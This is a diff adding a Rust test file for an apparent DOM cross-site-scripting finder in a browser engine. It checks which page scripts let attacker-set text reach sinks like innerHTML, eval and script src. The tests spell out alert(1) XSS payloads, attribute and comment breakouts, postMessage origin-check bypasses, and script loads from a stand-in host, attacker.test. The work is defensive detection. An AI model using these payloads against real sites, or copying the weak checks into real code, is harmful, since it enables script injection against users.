@@ -1,0 +1,811 @@
+//! Pages that an attacker's page opens, and what of them is a finding. Each finding is run once more as a plain page: with its
+//! texts from the start, nobody to ask, and nothing but the program itself to say that it ran. The pages are those of
+//! testing/findings, whose check performs the same attacks in Chrome.
+
+#[path = "../../layout/tests/common/ahem.rs"]
+mod ahem;
+
+use renderer_base::Work;
+use renderer_heap::{Value, World};
+use renderer_html::Parser;
+use renderer_js::interpret::Rest as Script;
+use renderer_js::store::Store;
+use renderer_page::{Answer, Pages, Rest, Visit};
+use renderer_solver::{Came, Explorer, Finding, Key, Sink, Step, Waits};
+
+const VISIT: &[(&str, &str)] = &[
+    ("location.hash", "#a"),
+    ("location.search", "?q=1"),
+    ("window.name", ""),
+];
+
+fn findings(markup: &str) -> Vec<Finding> {
+    explore(markup).0
+}
+
+/// The findings, and how many attacks were made.
+fn explore(markup: &str) -> (Vec<Finding>, i32) {
+    let store = renderer_page::store();
+    let mut explorer = Explorer::new(&store, markup, &Visit::of(VISIT));
+    let mut turns = 0;
+    while turns < 1000 && !matches!(explorer.turn(1000), Waits::Nothing | Waits::Again(4..)) {
+        turns += 1;
+    }
+    (explorer.findings, explorer.attacks)
+}
+
+/// Whether a page whose sources hold these texts calls `alert`.
+fn fires(markup: &str, finding: &Finding) -> bool {
+    let set = |name: &str, visit: &str| {
+        let text = finding.set.iter().find(|(source, _)| source == name);
+        text.map_or(visit.to_owned(), |(_, text)| text.clone())
+    };
+    let sources: Vec<_> = VISIT
+        .iter()
+        .map(|(name, visit)| (*name, set(name, visit)))
+        .collect();
+    let sources: Vec<_> = sources
+        .iter()
+        .map(|(name, text)| (*name, &text[..]))
+        .collect();
+    let store = renderer_page::store();
+    let mut world = World::new(&renderer_page::heap(1 << 32));
+    let mut pages = Pages::new(&store);
+    pages.open(&mut world, &Visit::of(&sources));
+    let parser = Pages::parser(&world);
+    Parser::feed(&mut world.mem, parser, Value::name(store.name(markup).0));
+    Parser::close(&mut world.mem, parser);
+    loop {
+        match pages.run(&mut world, &mut Work::new(1 << 20)) {
+            Rest::Quantum | Rest::Script(Script::Quantum) => {}
+            Rest::Full | Rest::Script(Script::Full) => world.collect(),
+            Rest::Script(Script::Missing(code)) => {
+                renderer_js::make(&store, code, 1 << 20).expect("built")
+            }
+            Rest::Script(Script::Fork { likely, .. }) => {
+                let path = Pages::path(&world);
+                world
+                    .mem
+                    .edit(path)
+                    .answer(likely.expect("a text answers every question about it"));
+            }
+            Rest::Script(Script::Read { text, entry, .. }) => {
+                renderer_js::read(&store, &mut world, text, entry, u32::MAX).expect("built")
+            }
+            Rest::Ask(asked) => pages.answer(&mut world, asked.id, 0, Answer::Failed),
+            Rest::Waits { .. } => {}
+            Rest::Fired(_) => return true,
+            Rest::Done => return false,
+            rest => panic!("a page rests for {rest:?}"),
+        }
+    }
+}
+
+fn check(markup: &str, expected: &[(&str, &str)]) {
+    check_at(Sink::DocumentWrite, markup, expected);
+}
+
+/// The steps of the page's findings at one sink, one text each.
+fn check_at(sink: Sink, markup: &str, expected: &[(&str, &str)]) {
+    let found = findings(markup);
+    for finding in &found {
+        assert_eq!(finding.sink, sink);
+        assert!(
+            fires(markup, finding),
+            "{finding:?} runs nothing on\n{markup}"
+        );
+    }
+    let steps: Vec<_> = found
+        .iter()
+        .map(|finding| match &finding.set[..] {
+            [(source, text)] => (&source[..], &text[..]),
+            steps => panic!("{steps:?}"),
+        })
+        .collect();
+    assert_eq!(steps, expected, "{markup}");
+}
+
+#[test]
+fn a_name_that_is_written_runs() {
+    check(
+        include_str!("../../../testing/findings/pages/name-write.html"),
+        &[("window.name", "<script>alert(1)</script>")],
+    );
+}
+
+/// The parser says that the text stands in the quoted value of an attribute, and the page asks for a prefix of its own.
+#[test]
+fn a_part_leaves_the_place_it_is_written_to() {
+    check(
+        include_str!("../../../testing/findings/pages/name-attribute.html"),
+        &[("window.name", "go:\"><script>alert(1)</script>")],
+    );
+}
+
+/// The browser spells `<` and `\"` of a fragment as `%3C` and `%22`, so that nothing of it is markup.
+#[test]
+fn a_fragment_is_no_markup() {
+    check(
+        include_str!("../../../testing/findings/pages/hash-write.html"),
+        &[],
+    );
+}
+
+/// What the page takes from elsewhere is not the attacker's to set.
+#[test]
+fn a_text_that_nobody_sets_is_no_finding() {
+    check(
+        "<script>document.write(unknown('greeting', 'hi'))</script>",
+        &[],
+    );
+    check(
+        "<script>if (unknown('mode', 'plain') === 'raw') document.write(name)</script>",
+        &[],
+    );
+}
+
+/// A page that takes a text without `<` alone is left as it is.
+#[test]
+fn a_page_that_refuses_markup_is_no_finding() {
+    check(
+        include_str!("../../../testing/findings/pages/name-refused.html"),
+        &[],
+    );
+}
+
+/// Decoded, the same is one: the text is sought as the address spells it.
+#[test]
+fn a_decoded_fragment_is_markup() {
+    check(
+        include_str!("../../../testing/findings/pages/hash-decoded.html"),
+        &[("location.hash", "#%3Cscript%3Ealert(1)%3C/script%3E")],
+    );
+}
+
+/// A query is read by its parameters. Another query is another document request, so the finding says that the server was not
+/// asked for it.
+#[test]
+fn a_parameter_is_written_decoded() {
+    let page = include_str!("../../../testing/findings/pages/query-decoded.html");
+    check(
+        page,
+        &[("location.search", "?q=%3Cscript%3Ealert(1)%3C/script%3E")],
+    );
+    assert!(findings(page)[0].not_asked);
+}
+
+/// One function writes for all of a page. Its callers are told apart, and so are the sources that they take.
+#[test]
+fn callers_of_one_function_are_told_apart() {
+    let program = |n| format!("<script>alert({n})</script>");
+    let (name, hash) = (program(1), "#%3Cscript%3Ealert(2)%3C/script%3E");
+    check(
+        include_str!("../../../testing/findings/pages/helper-sources.html"),
+        &[("window.name", &name), ("location.hash", hash)],
+    );
+    // The caller that checks is attacked too, and nothing comes of it.
+    let page = include_str!("../../../testing/findings/pages/helper-checked.html");
+    let (found, attacks) = explore(page);
+    assert_eq!((found.len(), attacks), (1, 2), "{found:?}");
+    check(page, &[("window.name", &name)]);
+    // One call with another cut each time is one use.
+    let page = "<script>var i = 0; while (i < 3) document.write(name.slice(i++))</script>";
+    assert_eq!(explore(page).0.len(), 1);
+    // Of two calls in one function whose cuts differ, each is found by itself.
+    let page = "<script>function html(text) { document.write(text) } html(name.slice(1)); html(name.slice(2))</script>";
+    assert_eq!(explore(page).0.len(), 2);
+}
+
+/// So many paths come to one write that a proof is there before most of them. Where they differ in what no attacker sets, one attack is enough, whether it runs or not;
+/// where they differ in what the attacker's text was asked, none is made once one ran.
+#[test]
+fn a_write_is_attacked_once_for_all_that_differs_in_nothing() {
+    let page = |ask: &str, last: &str| {
+        let asks: String = (0..8).map(|i| ask.replace('?', &i.to_string())).collect();
+        format!(
+            "<script>var s = ''; {asks} {last} document.write('<p title=\"' + s + '\">' + name + '</p>')</script>"
+        )
+    };
+    let other = "if (unknown('u?', '') === 'x') s += '?';";
+    let asked = "if (name.includes('?')) s += '?';";
+    let counts = |ask, last| {
+        let (found, attacks) = explore(&page(ask, last));
+        (found.len(), attacks)
+    };
+    assert_eq!(counts(other, ""), (1, 1));
+    assert_eq!(counts(other, "if (!name.includes('<'))"), (0, 1));
+    let (found, attacks) = counts(asked, "");
+    assert!(found == 1 && attacks < 200, "{found} {attacks}");
+}
+
+/// Markup that a member of an element parses: no script of it runs, and the image that is not there says so.
+#[test]
+fn an_address_that_becomes_inner_html_is_a_finding() {
+    for (member, sink) in [
+        ("d.innerHTML = '<b>' + text + '</b>'", Sink::InnerHtml),
+        ("d.outerHTML = text", Sink::OuterHtml),
+        (
+            "d.insertAdjacentHTML('beforeend', text)",
+            Sink::InsertAdjacentHtml,
+        ),
+        ("d.setHTMLUnsafe(text)", Sink::SetHtmlUnsafe),
+        (
+            "document.createRange().createContextualFragment(text)",
+            Sink::ContextualFragment,
+        ),
+    ] {
+        let page = format!(
+            "<div id=d></div><script>var d = document.getElementById('d'),
+             text = decodeURIComponent(location.hash.slice(1)); {member}</script>"
+        );
+        let hash = "#%3Cimg%20src=x%3A%20onerror=alert(1)%3E";
+        check_at(sink, &page, &[("location.hash", hash)]);
+    }
+    // Where the text stands in the markup, an attribute or a comment, it is left first.
+    for (member, sink, ends) in [
+        ("innerHTML = name", Sink::InnerHtml, ""),
+        (
+            "outerHTML = '<b title=\"' + name + '\">'",
+            Sink::OuterHtml,
+            "\">",
+        ),
+        (
+            "insertAdjacentHTML('beforeend', '<!--' + name)",
+            Sink::InsertAdjacentHtml,
+            "-->",
+        ),
+    ] {
+        let page = format!("<p id=p></p><script>document.getElementById('p').{member}</script>");
+        let name = format!("{ends}<img src=x: onerror=alert(1)>");
+        check_at(sink, &page, &[("window.name", &name)]);
+    }
+}
+
+/// The text of `srcdoc` is a document of the page's origin, and its scripts run.
+#[test]
+fn an_address_that_becomes_a_frames_document_is_a_finding() {
+    for member in [
+        "f.srcdoc = '<p>' + text",
+        "f.setAttribute('srcdoc', text)",
+        "g = document.createElement('iframe'); g.srcdoc = text; document.body.append(g)",
+    ] {
+        let page = format!(
+            "<iframe id=f></iframe><script>var text = decodeURIComponent(location.hash.slice(1)), g; {member}</script>"
+        );
+        let hash = "#%3Cscript%3Ealert(1)%3C/script%3E";
+        check_at(Sink::Srcdoc, &page, &[("location.hash", hash)]);
+    }
+    // One of an origin of its own is nobody's.
+    let page = "<iframe id=f sandbox=allow-scripts></iframe><script>f.srcdoc = decodeURIComponent(location.hash.slice(1))</script>";
+    assert_eq!(explore(page).0, []);
+}
+
+/// Whether a name is in a `Set` is not asked yet, only looked up for the name at hand. So nobody seeks a name that the page would
+/// write, and the result says that it is not whole.
+#[test]
+fn what_is_only_assumed_is_said() {
+    let store = renderer_page::store();
+    let page = "<script>var o = Object.defineProperty({}, name.slice(0, 4), { value: 1 });
+        if (o['<img']) document.write(name)</script>";
+    let mut explorer = Explorer::new(&store, page, &Visit::of(VISIT));
+    while explorer.turn(1000) == Waits::New {}
+    let words = "a property defined by an unknown";
+    assert!(explorer.findings.is_empty());
+    assert_eq!(explorer.assumed().collect::<Vec<_>>(), [(words, true)]);
+    assert_eq!(explorer.ended[0].assumed, [words]);
+    for has in ["['<img'].includes", "new Set(['<img']).has"] {
+        let page = format!("<script>if ({has}(name.slice(0, 4))) document.write(name)</script>");
+        let mut explorer = Explorer::new(&store, &page, &Visit::of(VISIT));
+        while explorer.turn(1000) == Waits::New {}
+        let assumed = explorer.assumed().count();
+        assert_eq!((explorer.findings.len(), assumed), (1, 0), "{has}");
+    }
+}
+
+/// What is made of the text of an object, or of an item that is not there, is asked of the path like any other.
+#[test]
+fn what_an_object_gives_for_a_text_is_not_assumed() {
+    let store = renderer_page::store();
+    for script in [
+        "var to = new URL(location.href); to.hash = ''; history.replaceState(null, '', to); fetch(location.pathname + '/x')",
+        "fetch(new Date(localStorage.getItem('last')) > new Date() ? 'late' : 'soon')",
+    ] {
+        let page = format!("<script>{script}</script>");
+        let visit = [
+            ("location.href", "https://a.test/p/x?q#a"),
+            ("location.pathname", "/p/x"),
+        ];
+        let mut explorer = Explorer::new(&store, &page, &Visit::of(&visit));
+        for _ in 0..100 {
+            explorer.turn(1000);
+            for ask in explorer.asks() {
+                explorer.came(ask.number, Came::Unsent);
+            }
+        }
+        assert_eq!(explorer.assumed().collect::<Vec<_>>(), [], "{script}");
+        assert!(!explorer.records.is_empty(), "{script}");
+    }
+}
+
+/// The explorer once it rests on a page with this script, of which no request is answered.
+fn solved<'s>(store: &'s Store, script: &str, visit: &[(&'static str, &str)]) -> Explorer<'s> {
+    let markup = format!("<!doctype html><body><p id=p>p</p><script>{script}</script>");
+    let mut explorer = Explorer::new(store, &markup, &Visit::of(visit));
+    explorer.measures_with(Box::new(ahem::Ahem::read()));
+    for _ in 0..1000 {
+        let waits = explorer.turn(1000);
+        for ask in explorer.asks() {
+            explorer.came(ask.number, Came::Unsent);
+        }
+        if matches!(waits, Waits::Nothing | Waits::Again(4..) | Waits::Acts(2..)) {
+            break;
+        }
+    }
+    explorer
+}
+
+/// The attack on a page at `https://a.test/p/x` that has a program run from an address, and what the attacker does for it.
+fn check_address(script: &str, sink: Sink, opened: &str, served: &str) {
+    let store = renderer_page::store();
+    let visit = [
+        ("location.href", "https://a.test/p/x?q#a"),
+        ("location.hash", "#a"),
+        ("location.search", "?q"),
+    ];
+    let explorer = solved(&store, script, &visit);
+    let mut steps = Vec::new();
+    if !served.is_empty() {
+        steps.push(Step::Serve {
+            method: "GET".to_owned(),
+            address: served.to_owned(),
+            body: "alert(1)".to_owned(),
+        });
+    }
+    steps.push(Step::Open {
+        address: format!("https://a.test/p/x{opened}"),
+        name: None,
+        referrer: None,
+    });
+    let found: Vec<_> = explorer.findings.iter().collect();
+    let [finding] = &found[..] else {
+        panic!("one finding: {found:?} {:?}\n{script}", explorer.unsought());
+    };
+    assert_eq!((finding.sink, &finding.steps), (sink, &steps), "{script}");
+    assert_eq!(explorer.unsought(), [""; 0], "{script}");
+}
+
+#[test]
+fn an_address_runs_a_program_or_loads_one() {
+    let text = "var text = location.hash.slice(1);";
+    let runs = "?q#javascript:alert(1)//";
+    for script in [
+        "location.assign(text)",
+        "location.replace(text)",
+        "document.location = text",
+        "var a = document.createElement('a'); a.setAttribute('href', text); a.click()",
+        "document.body.append(document.createElement('form')); document.forms[0].action = text;
+         document.forms[0].submit()",
+        "var f = document.createElement('iframe'); f.src = text; document.body.append(f)",
+    ] {
+        let sink = match script {
+            script if script.contains("click") => Sink::Link,
+            script if script.contains("submit") => Sink::Form,
+            script if script.contains("iframe") => Sink::Frame,
+            _ => Sink::Location,
+        };
+        check_address(&format!("{text} {script}"), sink, runs, "");
+    }
+    let load = "var s = document.createElement('script'); s.src = text; document.body.append(s);";
+    for (before, opened, served) in [
+        ("", "https://attacker.test/", "https://attacker.test/"),
+        (
+            "text = 'https:' + text;",
+            "//attacker.test/",
+            "https://attacker.test/",
+        ),
+        (
+            "text = location.origin + text + '/s.js';",
+            ".attacker.test/",
+            "https://a.test.attacker.test//s.js",
+        ),
+        (
+            "text = '/' + text;",
+            "/attacker.test/",
+            "https://attacker.test/",
+        ),
+        (
+            "document.head.innerHTML = '<base>'; document.head.firstChild.href = text; text = 's.js';",
+            "https://attacker.test/",
+            "https://attacker.test/s.js",
+        ),
+        (
+            "if (text.startsWith('http')) throw 0;",
+            "//attacker.test/",
+            "https://attacker.test/",
+        ),
+    ] {
+        let script = format!("{text} {before} {load}");
+        check_address(&script, Sink::Script, &format!("?q#{opened}"), served);
+    }
+}
+
+/// A text that the page has compiled, wherever in it the attacker's stands.
+#[test]
+fn a_text_that_is_compiled_runs() {
+    let store = renderer_page::store();
+    let mut wrong = Vec::new();
+    for (script, sink, runs) in [
+        ("eval(text)", Sink::Eval, "alert(1)"),
+        (
+            "eval('var a = ' + text + ', b = 2')",
+            Sink::Eval,
+            "alert(1)",
+        ),
+        ("eval(\"f('\" + text + \"')\")", Sink::Eval, "'-alert(1)-'"),
+        ("(0, eval)('`' + text + '`')", Sink::Eval, "${alert(1)}"),
+        ("(0, eval)('var a = b' + text)", Sink::Eval, "a=alert(1),b"),
+        ("(0, eval)('// ' + text)", Sink::Eval, "\nalert(1)\n"),
+        (
+            "new Function('a', 'return a.' + text)({})",
+            Sink::Function,
+            "a=alert(1),b",
+        ),
+        (
+            "Function('return \"' + text + '\"')()",
+            Sink::Function,
+            "\"-alert(1)-\"",
+        ),
+        ("setTimeout(text)", Sink::Timer, "alert(1)"),
+        ("setTimeout('f(' + text + ')', 5)", Sink::Timer, "alert(1)"),
+        (
+            "p.setAttribute('onclick', text); p.click()",
+            Sink::Handler,
+            "alert(1)",
+        ),
+        (
+            "p.setAttribute('onclick', 'f(\"' + text + '\")'); p.click()",
+            Sink::Handler,
+            "\"-alert(1)-\"",
+        ),
+        (
+            "location = 'javascript:f(' + text + ')'",
+            Sink::Location,
+            "alert(2)",
+        ),
+        (
+            "var s = document.createElement('script'); s.text = 'var x = ' + text; p.append(s)",
+            Sink::ScriptText,
+            "alert(1)",
+        ),
+    ] {
+        let script = format!("function f() {{}} var text = name; {script}");
+        let explorer = solved(&store, &script, VISIT);
+        let found = explorer.findings.iter();
+        let found: Vec<_> = found.map(|of| (of.sink, of.set.clone())).collect();
+        let set = vec![("window.name".to_owned(), runs.to_owned())];
+        let gaps: Vec<_> = explorer.ended.iter().filter_map(|end| end.gap).collect();
+        let mut unsought = explorer.unsought();
+        // What the page clicks itself nobody clicked.
+        unsought.retain(|what| sink != Sink::Handler || !what.contains("a click of the person"));
+        if (&found, &unsought, &gaps) != (&vec![(sink, set)], &Vec::new(), &Vec::new()) {
+            wrong.push(format!("{script}: {found:?} {unsought:?} {gaps:?}"));
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// What a page of another origin posts: its data is any value that JSON spells, and its origin one that an attacker may have.
+#[test]
+fn a_message_that_a_page_trusts_runs() {
+    const PLAIN: &str = "https://attacker.test";
+    let store = renderer_page::store();
+    let mut wrong = Vec::new();
+    // `I`: the markup with the program.
+    for (listener, posts) in [
+        ("p.innerHTML = e.data", &[(r#""I""#, PLAIN)][..]),
+        ("p.innerHTML = e.data.a.b", &[(r#"{"a":{"b":"I"}}"#, PLAIN)]),
+        (
+            "if (e.data.type === 'x') p.innerHTML = e.data.text",
+            &[(r#"{"type":"x","text":"I"}"#, PLAIN)],
+        ),
+        (
+            "var of = JSON.parse(e.data); if (of.go) p.innerHTML = of.go",
+            &[(r#""{\"go\":\"I\"}""#, PLAIN)],
+        ),
+        (
+            "if (e.origin.indexOf('https://a.test') === 0) p.innerHTML = e.data",
+            &[(r#""I""#, "https://a.test.attacker.test")],
+        ),
+        (
+            "if (/^https:\\/\\/a.test/.test(e.origin)) p.innerHTML = e.data",
+            &[(r#""I""#, "https://aatest.attacker.test")],
+        ),
+        (
+            "if (e.origin.endsWith('a.test')) p.innerHTML = e.data",
+            &[(r#""I""#, "https://attackera.test")],
+        ),
+        // Nobody but b.test posts as that.
+        (
+            "if (e.origin === 'https://b.test') p.innerHTML = e.data",
+            &[],
+        ),
+        (
+            "if (window.is) p.innerHTML = e.data; else is = e.data === 'first'",
+            &[(r#""first""#, PLAIN), (r#""I""#, PLAIN)],
+        ),
+    ] {
+        let script = format!("onmessage = e => {{ {listener} }};");
+        let explorer = solved(&store, &script, VISIT);
+        let found: Vec<_> = explorer.findings.iter().map(|of| &of.steps[1..]).collect();
+        // Which of the attacks it was is no matter.
+        let said = format!("{found:?}");
+        let number = said
+            .split("alert(")
+            .nth(1)
+            .and_then(|of| of.split(')').next());
+        let image = format!("<img src=x: onerror=alert({})>", number.unwrap_or_default());
+        let post = |(data, from): &(&str, &str)| Step::Post {
+            data: data.replace('I', &image),
+            from: (*from).to_owned(),
+        };
+        let posts: Vec<_> = posts.iter().map(post).collect();
+        let is_as_stated = match &found[..] {
+            [] => posts.is_empty(),
+            [one] => **one == posts[..],
+            _ => false,
+        };
+        if !is_as_stated {
+            let gaps: Vec<_> = explorer.ended.iter().filter_map(|end| end.gap).collect();
+            wrong.push(format!(
+                "{script}: {found:?} {:?} {gaps:?}",
+                explorer.unsought()
+            ));
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// What runs where the person clicks: the listeners of what they click and of what that stands in, and what the element does by itself. What
+/// no pointer comes to is clicked by its key, if it has one.
+#[test]
+fn a_click_of_the_person_runs() {
+    let store = renderer_page::store();
+    let link = "javascript:alert(1)//";
+    let mut wrong = Vec::new();
+    for (script, sink, set, on, key) in [
+        (
+            "var a = document.createElement('a'); a.href = text; a.append('a'); p.append(a)",
+            Sink::Link,
+            link,
+            "#p > a:nth-of-type(1)",
+            None,
+        ),
+        (
+            "var a = document.createElement('a'); a.href = text; p.append(a)",
+            Sink::Link,
+            link,
+            "#p > a:nth-of-type(1)",
+            Some(Key::Enter),
+        ),
+        (
+            "p.innerHTML = '<b onclick=\"' + text.replace(/[<>\"\\s]/g, '') + '\">b</b>'",
+            Sink::Handler,
+            "alert(1)",
+            "#p > b:nth-of-type(1)",
+            None,
+        ),
+        (
+            "p.innerHTML = '<input type=checkbox style=pointer-events:none>'; p.firstChild.onclick = () => eval(text)",
+            Sink::Eval,
+            "alert(1)",
+            "#p > input:nth-of-type(1)",
+            Some(Key::Space),
+        ),
+        (
+            "p.innerHTML = '<div style=overflow:hidden;height:0><button>b</button></div>'; p.onclick = () => eval(text)",
+            Sink::Eval,
+            "alert(1)",
+            "#p > div:nth-of-type(1) > button:nth-of-type(1)",
+            Some(Key::Enter),
+        ),
+        (
+            "p.innerHTML = '<div style=height:9999px></div><b>b</b>'; p.lastChild.onclick = () => eval(text)",
+            Sink::Eval,
+            "alert(1)",
+            "#p > b:nth-of-type(1)",
+            None,
+        ),
+        (
+            "p.innerHTML = '<form id=f><input type=submit></form>'; document.forms[0].action = text",
+            Sink::Form,
+            link,
+            "#f > input:nth-of-type(1)",
+            None,
+        ),
+        (
+            "p.innerHTML = '<b></b><button></button>'; document.onclick = e => { if (e.isTrusted) eval(text) }",
+            Sink::Eval,
+            "alert(1)",
+            "#p > button:nth-of-type(1)",
+            None,
+        ),
+        (
+            "p.onmousedown = () => { p.innerHTML = '<i>i</i>'; p.firstChild.onclick = () => eval(text) }",
+            Sink::Eval,
+            "alert(1)",
+            "#p > i:nth-of-type(1)",
+            None,
+        ),
+    ] {
+        let script = format!("var text = name; {script}");
+        let explorer = solved(&store, &script, VISIT);
+        let found: Vec<_> = explorer.findings.iter().collect();
+        let on = on.to_owned();
+        let click = key.map_or(Step::Click { on: on.clone() }, |key| Step::Press {
+            on,
+            key,
+        });
+        let is_as_stated = match &found[..] {
+            [one] => {
+                // Which attack it was is not said.
+                let text = one.set[0].1.replace(['1', '2', '3', '4'], "1");
+                one.sink == sink && text == set && one.steps.last() == Some(&click)
+            }
+            _ => false,
+        };
+        if !is_as_stated {
+            let gaps: Vec<_> = explorer.ended.iter().filter_map(|end| end.gap).collect();
+            wrong.push(format!(
+                "{script}: {found:?} {:?} {gaps:?} {:?}",
+                explorer.unsought(),
+                explorer.threw
+            ));
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// A link in an image has no box here, and its key comes to it as to any other link.
+#[test]
+fn a_link_of_an_image_is_pressed() {
+    let store = renderer_page::store();
+    let link =
+        "p.innerHTML = '<svg><a><text y=20>b</text></a></svg>'; var a = p.querySelector('a');";
+    for href in [
+        "a.setAttribute('href', name)",
+        "a.setAttributeNS('http://www.w3.org/1999/xlink', 'xlink:href', name)",
+    ] {
+        let explorer = solved(&store, &format!("{link} {href}"), VISIT);
+        let steps: Vec<_> = explorer.findings.iter().map(|of| &of.steps[..]).collect();
+        assert!(
+            matches!(
+                steps[..],
+                [[
+                    ..,
+                    Step::Press {
+                        key: Key::Enter,
+                        ..
+                    }
+                ]]
+            ),
+            "{href}: {steps:?} {:?}",
+            explorer.unsought()
+        );
+    }
+}
+
+/// What nobody can click is no finding, and is said.
+#[test]
+fn what_nobody_can_click_is_said() {
+    let store = renderer_page::store();
+    for (script, on) in [
+        ("p.innerHTML = '<div></div>'", "div"),
+        ("p.innerHTML = '<b hidden>b</b>'", "b"),
+        ("p.innerHTML = '<b style=visibility:hidden>b</b>'", "b"),
+        ("p.innerHTML = '<b inert>b</b>'", "b"),
+        (
+            "p.innerHTML = '<b>b</b><div style=position:fixed;inset:0></div>'",
+            "b",
+        ),
+        ("p.innerHTML = '<a href=x tabindex=-1></a>'", "a"),
+    ] {
+        let script = format!("var text = name; {script}; p.firstChild.onclick = () => eval(text)");
+        let explorer = solved(&store, &script, VISIT);
+        let said = format!(
+            "a click does something at #p > {on}:nth-of-type(1), and neither a pointer nor the keys come to it"
+        );
+        let found = &explorer.findings;
+        assert!(found.is_empty(), "{script}: {found:?}");
+        let unsought = explorer.unsought();
+        assert!(unsought.contains(&said), "{script}: {unsought:?}");
+    }
+}
+
+/// The address of the page that opened this one, which that has sent whole.
+#[test]
+fn an_address_that_a_page_came_from_runs() {
+    let store = renderer_page::store();
+    let script = "if (document.referrer !== '') p.innerHTML = unescape(document.referrer);";
+    let explorer = solved(&store, script, VISIT);
+    let steps: Vec<_> = explorer.findings.iter().map(|of| &of.steps[..]).collect();
+    let [[Step::Open { referrer, .. }]] = steps[..] else {
+        panic!("one finding: {steps:?} {:?}", explorer.unsought());
+    };
+    let opened_from = "https://attacker.test/%3Cimg%20src=x%3A%20onerror=alert(2)%3E";
+    assert_eq!(referrer.as_deref(), Some(opened_from));
+}
+
+/// An address that the page asks a server at is the attacker's server's, and so is what comes from there.
+#[test]
+fn a_reply_of_the_attackers_server_runs() {
+    let store = renderer_page::store();
+    for script in [
+        "fetch(name).then(r => r.text()).then(t => { p.innerHTML = t })",
+        "fetch(name).then(r => r.json()).then(t => { p.innerHTML = t.html })",
+        "var x = new XMLHttpRequest; x.open('GET', name); x.onload = () => { p.innerHTML = x.responseText }; x.send()",
+    ] {
+        let visit = [VISIT, &[("location.href", "https://a.test/p")]].concat();
+        let explorer = solved(&store, script, &visit);
+        let found: Vec<_> = explorer.findings.iter().collect();
+        let [asks, runs] = &found[..] else {
+            panic!("{script}: {found:?} {:?}", explorer.unsought());
+        };
+        let sent = asks.request.as_ref().expect("the page asks");
+        let sent = (&*sent.method, &*sent.address);
+        assert_eq!(
+            (asks.sink, sent),
+            (Sink::Request, ("GET", "https://attacker.test/"))
+        );
+        assert_eq!((runs.sink, &runs.request), (Sink::InnerHtml, &None));
+        let [
+            Step::Serve {
+                address,
+                body,
+                method: _,
+            },
+            Step::Open { name, .. },
+        ] = &runs.steps[..]
+        else {
+            panic!("{script}: {runs:?}");
+        };
+        assert_eq!(address, "https://attacker.test/");
+        assert!(body.contains("onerror=alert("), "{body}");
+        assert_eq!(name.as_deref(), Some("https://attacker.test/"));
+    }
+}
+
+/// An address is a program itself: a label and a comment, which a line break ends.
+#[test]
+fn a_program_stands_behind_what_the_text_begins_with() {
+    let store = renderer_page::store();
+    let script = "if (document.referrer !== '') eval(unescape(document.referrer));";
+    let explorer = solved(&store, script, VISIT);
+    let steps: Vec<_> = explorer.findings.iter().map(|of| &of.steps[..]).collect();
+    let [[Step::Open { referrer, .. }]] = steps[..] else {
+        panic!("one finding: {steps:?} {:?}", explorer.unsought());
+    };
+    let opened_from = "https://attacker.test/%0Aalert(2)//";
+    assert_eq!(referrer.as_deref(), Some(opened_from));
+}
+
+/// A page whose text cannot leave its path is not attacked, and one that nobody could attack says so.
+#[test]
+fn what_is_not_sought_is_said() {
+    let store = renderer_page::store();
+    let of = |script: &str| {
+        let explorer = solved(&store, script, VISIT);
+        assert!(explorer.findings.is_empty(), "{script}");
+        explorer.unsought()
+    };
+    let load = "var s = document.createElement('script'); s.src = '/p/' + name; p.append(s);";
+    assert_eq!(of(load), [""; 0]);
+    let framed = "var f = document.createElement('iframe'); f.src = name.slice(0, 5); p.append(f);";
+    assert_eq!(of(framed), [""; 0]);
+    let comes =
+        "an attacker's text comes to innerHTML, and none was found that runs a program there";
+    assert_eq!(of("p.innerHTML = name.toUpperCase()"), [comes]);
+    assert_eq!(
+        of("p.onkeydown = print; p.onclick = print"),
+        ["the page hears keydown, which only a person causes and the solver cannot do"]
+    );
+}
